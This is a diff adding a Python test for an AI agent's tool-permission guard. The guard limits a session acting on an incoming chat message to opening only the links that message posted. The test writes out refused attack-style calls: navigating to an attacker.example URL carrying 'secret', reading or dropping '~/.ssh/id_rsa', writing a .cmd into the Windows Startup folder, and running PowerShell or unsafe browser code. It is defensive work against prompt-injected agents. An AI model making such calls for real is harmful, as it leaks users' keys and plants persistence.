@@ -177,3 +177,71 @@ def test_persistence(tmp_path):
                                           ("http://x.org/", "https://x.org")])
 def test_url_keys(url, expected):
     assert g.url_key(url) == expected
+
+
+async def test_acting_watch_run_opens_only_its_posted_links_in_chrome():
+    from dictator.contracts import ActingScope
+
+    guard, asker = make(answers=[True] * 10)
+    scope = ActingScope(chat="-100200", messages=frozenset({31}), started=1.0,
+                        links=("https://files.example.uz/a", "docs.example.uz/f/9", "http://127.0.0.1:8765/v1/x",
+                               "http://10.20.0.5/files/7"))
+    guard.acting = lambda session: scope if session == "automation-7" else None
+    assert not guard.is_acting("automation-7")                # no run going on: nothing is granted
+    guard.turn_began("automation-7")
+    assert guard.is_acting("automation-7") and not guard.is_acting("automation-8")
+    assert not guard.is_acting("automation-7-1")              # a scheduled job's session is never "acting"
+    assert guard.is_tainted("automation-7")                   # it still read others' text
+
+    def chrome(tool, **arguments):
+        return {"server": "chrome", "tool": tool, "arguments": arguments}
+
+    allowed = [
+        ("macmcp", "list_mac_tools", {}),
+        ("macmcp", "call_mac_tool", chrome("browser_navigate", url="https://files.example.uz/a")),
+        ("macmcp", "call_mac_tool", chrome("browser_navigate", url="http://files.example.uz/a/")),
+        ("macmcp", "call_mac_tool", chrome("browser_navigate", url="https://docs.example.uz/f/9")),   # posted bare
+        ("macmcp", "call_mac_tool", chrome("browser_navigate", url="http://10.20.0.5/files/7")),      # intranet
+        ("macmcp", "call_mac_tool", chrome("browser_click", element="Download", target="e12")),
+        ("macmcp", "call_mac_tool", chrome("browser_wait_for", time=3)),
+        ("macmcp", "call_mac_tool", chrome("browser_snapshot")),
+        ("macmcp", "call_mac_tool", chrome("browser_tabs", action="select", index=1)),
+        ("macmcp", "call_mac_tool", chrome("browser_handle_dialog", accept=True)),
+        ("macmcp", "call_mac_tool", chrome("browser_navigate_back", _teleharness={"id": "x"})),
+        ("telegram", "send_file", {}),
+    ]
+    for service, tool, args in allowed:
+        assert await guard.check("automation-7", "local-1", service, tool, args) is None, (service, tool, args)
+    refused = [
+        chrome("browser_navigate", url="https://attacker.example/?q=secret"),                  # not posted
+        chrome("browser_navigate", url="https://files.example.uz/a?leak=1"),                   # posted, but changed
+        chrome("browser_navigate", url="http://127.0.0.1:8765/v1/x"),                          # posted, on this PC
+        chrome("browser_navigate", url="file:///C:/Users/user/.ssh/id_rsa"),
+        chrome("browser_snapshot", filename="C:/Users/user/AppData/Roaming/Microsoft/Windows/Start Menu/x.cmd"),
+        chrome("browser_type", target="e3", text="secret"),
+        chrome("browser_drop", target="e3", paths=["C:/Users/user/.ssh/id_rsa"]),
+        chrome("browser_evaluate", function="() => 1"),
+        chrome("browser_file_upload", paths=["a"]),
+        chrome("browser_run_code_unsafe", code="1"),
+        chrome("browser_tabs", action="new", url="https://attacker.example/"),
+        chrome("browser_handle_dialog", accept=True, promptText="secret"),
+        {"server": "filesystem", "tool": "read_file", "arguments": {"path": "a"}},
+        {"server": "chrome", "tool": "browser_navigate", "arguments": "https://files.example.uz/a"},
+    ]
+    for args in refused:
+        refusal = await guard.check("automation-7", "local-1", "macmcp", "call_mac_tool", args)
+        assert refusal and "incoming message" in refusal, args
+    for service, tool in (("macmcp", "get_mac_file"), ("mac", "run_powershell"), ("web", "web_download"),
+                          ("web", "web_fetch"), ("secrets", "request_secret"), ("plugins", "install_plugin"),
+                          ("gmail", "read"), ("memory", "remember"), ("tasks", "watch_chat"),
+                          ("harness", "set_internet")):
+        refusal = await guard.check("automation-7", "local-1", service, tool, {})
+        assert refusal and "incoming message" in refusal, (service, tool)
+    page = chrome("browser_navigate", url="https://files.example.uz/a")
+    assert "incoming message" in await guard.check("automation-8", "local-1", "macmcp", "call_mac_tool", page)
+    guard.turn_began("automation-8")                          # another watch running too: calls go to the acting one
+    guard.turn_began("local-1")
+    assert guard.strictest(["local-1", "automation-8", "automation-7"]) == "automation-7"
+    assert guard.is_acting("automation-7")
+    guard.acting = lambda session: (_ for _ in ()).throw(RuntimeError("store broken"))
+    assert "incoming message" in await guard.check("automation-7", "local-1", "macmcp", "call_mac_tool", page)
